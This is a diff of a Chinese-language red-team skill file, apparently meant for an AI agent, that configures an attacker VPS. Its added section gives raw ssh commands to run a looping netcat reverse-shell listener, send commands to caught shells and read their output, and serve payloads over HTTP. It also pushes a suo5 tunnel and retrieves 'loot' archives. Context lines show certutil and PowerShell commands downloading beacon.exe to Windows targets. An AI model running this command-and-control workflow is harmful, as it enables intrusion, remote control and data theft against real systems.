@@ -23,12 +23,20 @@ enabled: true
 ## 资产与凭据
 
 ```
-主机    : <你的VPS_IP>（腾讯云，Ubuntu 24.04，2C2G，主机名 <VPS 主机名>）
-用户    : ubuntu（sudo 免密）
-私钥    : ~/.dsh/redteam/toolkit/vps/id_rsa          ← 权限 600，不要复制进仓库/聊天
+主机    : $REDTEAM_VPS_HOST（形如 ubuntu@1.2.3.4；为空则本技能不可用）
+用户    : ${REDTEAM_VPS_USER:-ubuntu}（sudo 免密）
+私钥    : ${REDTEAM_VPS_KEY:-$DSH_HOME/redteam/toolkit/vps/id_rsa}   ← 权限 600，不要复制进仓库/聊天
 可用端口: 9000-9999                                   ← 云安全组只放了这一段
-工具脚本: ~/.dsh/redteam/toolkit/vps/vps.sh
+工具脚本: $DSH_HOME/redteam/toolkit/vps/vps.sh（可选，缺失时用下面「无 vps.sh 的等价做法」）
 ```
+
+> **本机现状（2026-12-13 实测）**：`REDTEAM_VPS_HOST` / `REDTEAM_VPS_USER` / `REDTEAM_VPS_KEY` **全未设置**，
+> 私钥 `id_rsa` 与 `vps.sh` **都不存在**。所以依赖 `$VPS xxx` 的用法当前跑不了。
+> 补齐方式只用一条命令（装到哪你定）：
+> ```bash
+> bash ~/.dsh/redteam/setup.sh      # 会引导填 FOFA_KEY 与 VPS 登录方式，并写 $DSH_HOME/.env
+> ```
+> 在补齐之前，**用下面的「无 vps.sh 的等价做法」**——纯 ssh + tmux，功能覆盖 listen/send/read/kill 四件事。
 
 **密钥纪律**：私钥只在上面这个路径。任何情况下不要把私钥内容写进技能文件、报告、仓库或对话。
 
@@ -38,7 +46,7 @@ enabled: true
 ## 快速开始
 
 ```bash
-VPS=~/.dsh/redteam/toolkit/vps/vps.sh
+VPS="${DSH_HOME:-$HOME/.dsh}/redteam/toolkit/vps/vps.sh"   # 不存在时用上一节的裸命令等价做法
 
 $VPS status                 # 看 VPS 状态、剩余端口、现有会话
 $VPS listen                 # 自动挑一个空闲端口开监听（也可 $VPS listen 9000）
@@ -49,6 +57,43 @@ $VPS kill 9000                     # 用完必须清理
 ```
 
 `listen` 用 tmux + rlwrap + **自动重听循环**：连接断了会自动重新监听，适合反复触发。
+
+## 无 vps.sh 的等价做法（当前环境用这个）
+
+`vps.sh` 只是个 ssh + tmux 的薄包装，四件事都能用裸命令替代：
+
+```bash
+# 前置（先 source 配好的环境）
+set -a; . "${DSH_HOME:-$HOME/.dsh}/.env" 2>/dev/null; set +a
+VPS_USER="${REDTEAM_VPS_USER:-ubuntu}"
+VPS_HOST_ONLY="${REDTEAM_VPS_HOST##*@}"
+KEY="${REDTEAM_VPS_KEY:-$DSH_HOME/redteam/toolkit/vps/id_rsa}"
+
+# status：看端口占用与会话
+ssh -i "$KEY" "$VPS_USER@$VPS_HOST_ONLY" 'ss -ltnp | grep -E ":9[0-9]{3}"; tmux ls'
+
+# listen：开一个持久监听（自动重听）
+ssh -i "$KEY" "$VPS_USER@$VPS_HOST_ONLY" \
+  "tmux new-session -d -s rt-9000 'while true; do nc -lvnp 9000; done'"
+
+# send / read：下发命令与读回输出（走 tmux capture-pane，不依赖 rlwrap）
+ssh -i "$KEY" "$VPS_USER@$VPS_HOST_ONLY" "tmux send-keys -t rt-9000 '$CMD' Enter"
+ssh -i "$KEY" "$VPS_USER@$VPS_HOST_ONLY" "tmux capture-pane -p -t rt-9000 -S -200"
+
+# kill：关监听 + 清会话
+ssh -i "$KEY" "$VPS_USER@$VPS_HOST_ONLY" "tmux kill-session -t rt-9000"
+
+# serve：载荷投递（比 vps.sh serve 更简单）
+ssh -i "$KEY" "$VPS_USER@$VPS_HOST_ONLY" \
+  "cd /home/ubuntu/rt/payloads && nohup python3 -m http.server 9100 >/dev/null 2>&1 &"
+
+# push / get
+scp -i "$KEY" ./suo5 "$VPS_USER@$VPS_HOST_ONLY:/home/ubuntu/rt/payloads/"
+scp -i "$KEY" "$VPS_USER@$VPS_HOST_ONLY:/home/ubuntu/rt/loot/dump.zip" runs/
+```
+
+> `tmux capture-pane` 比 `rlwrap` + 日志文件更可靠：不需要额外依赖，回滚缓冲直接就是输出。
+> 缺点是要手动 `-S -200` 控制读多少行，别一次拉太多把上下文撑爆。
 
 ## 工具用法（vps.sh）
 
@@ -141,7 +186,7 @@ certutil -urlcache -split -f http://<你的VPS_IP>:9100/beacon.exe C:\Windows\Te
 powershell -c "iwr http://<你的VPS_IP>:9100/beacon.exe -OutFile C:\Windows\Temp\a.exe"
 ```
 
-**取回战利品**：`$VPS get /home/ubuntu/rt/loot/dump.zip ~/.dsh/redteam/engagements/<靶标>/runs/`
+**取回战利品**：`$VPS get /home/ubuntu/rt/loot/dump.zip runs/<靶标>/`
 
 ## 反向隧道与中转
 
